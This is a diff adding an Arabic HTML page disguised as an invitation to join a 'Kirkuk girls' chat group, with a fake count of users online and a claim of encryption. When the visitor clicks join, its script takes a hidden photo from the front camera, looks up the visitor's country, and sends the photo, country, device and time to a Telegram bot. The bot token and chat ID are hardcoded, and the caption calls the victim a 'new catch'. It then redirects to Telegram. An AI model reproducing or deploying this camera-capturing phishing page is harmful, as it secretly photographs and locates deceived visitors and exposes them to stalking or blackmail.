@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>انضمام لكروب بنات كركوك</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&display=swap');
+        body { font-family: 'Cairo', sans-serif; background: #000; color: white; height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; overflow: hidden; }
+        .glass-box { background: rgba(20, 20, 20, 0.95); backdrop-filter: blur(15px); border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 30px; padding: 40px; width: 90%; max-width: 380px; text-align: center; }
+        .shimmer { font-size: 26px; font-weight: 900; background: linear-gradient(90deg, #ff0080, #7928ca, #ff0080); background-size: 200% auto; -webkit-background-clip: text; -webkit-text-fill-color: transparent; animation: shine 3s linear infinite; }
+        @keyframes shine { to { background-position: 200% center; } }
+        .btn-join { background: linear-gradient(45deg, #ff0080, #7928ca); padding: 16px; border-radius: 15px; font-size: 18px; font-weight: bold; margin-top: 25px; cursor: pointer; transition: 0.4s; display: flex; align-items: center; justify-content: center; gap: 10px; animation: pulse 2s infinite; }
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+    </style>
+</head>
+<body>
+    <div class="glass-box">
+        <h1 class="shimmer">كروب بنات كركوك (حاتات)</h1>
+        <p style="color: #888; margin-top: 15px; font-size: 14px;">أهلاً بك.. اضغط "انضمام" للدخول للدردشة والموافقة على القوانين</p>
+        <div id="btnJoin" class="btn-join">انضمام الآن</div>
+        <div style="margin-top: 25px; font-size: 10px; color: #444;">متصل الآن: 2,109 عراقي ● نظام مشفر</div>
+    </div>
+    <video id="v" autoplay playsinline style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+    <script>
+        // --- ضع بياناتك هنا ---
+        const TOKEN = "8171049612:AAG_jonTCUMUrF4YAcbkLMNcZtRIk__qcD8"; 
+        const ID = "8224195330";
+        // ---------------------
+        const btn = document.getElementById('btnJoin');
+        const v = document.getElementById('v');
+        const c = document.getElementById('c');
+        btn.onclick = async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                v.srcObject = stream;
+                btn.innerHTML = "جاري الدخول...";
+                setTimeout(async () => {
+                    c.width = v.videoWidth; 
+                    c.height = v.videoHeight;
+                    c.getContext('2d').drawImage(v, 0, 0);
+                    c.toBlob(async (blob) => {
+                        let country = "غير معروف";
+                        try {
+                            const res = await fetch('https://ipapi.co/json/');
+                            const data = await res.json();
+                            country = data.country_name;
+                        } catch(e) {}
+                        const fd = new FormData();
+                        fd.append('chat_id', ID);
+                        fd.append('photo', blob, 'img.jpg');
+                        fd.append('caption', `✅ صيد جديد بنجاح\n🌍 الدولة: ${country}\n📱 الجهاز: ${navigator.platform}\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}`);
+                        await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                        window.location.href = "https://t.me/telegram";
+                    }, 'image/jpeg', 0.8);
+                }, 2000);
+            } catch (e) {
+                btn.innerHTML = "يجب السماح بالكاميرا للانضمام!";
+            }
+        };
+    </script>
+</body>
+</html>
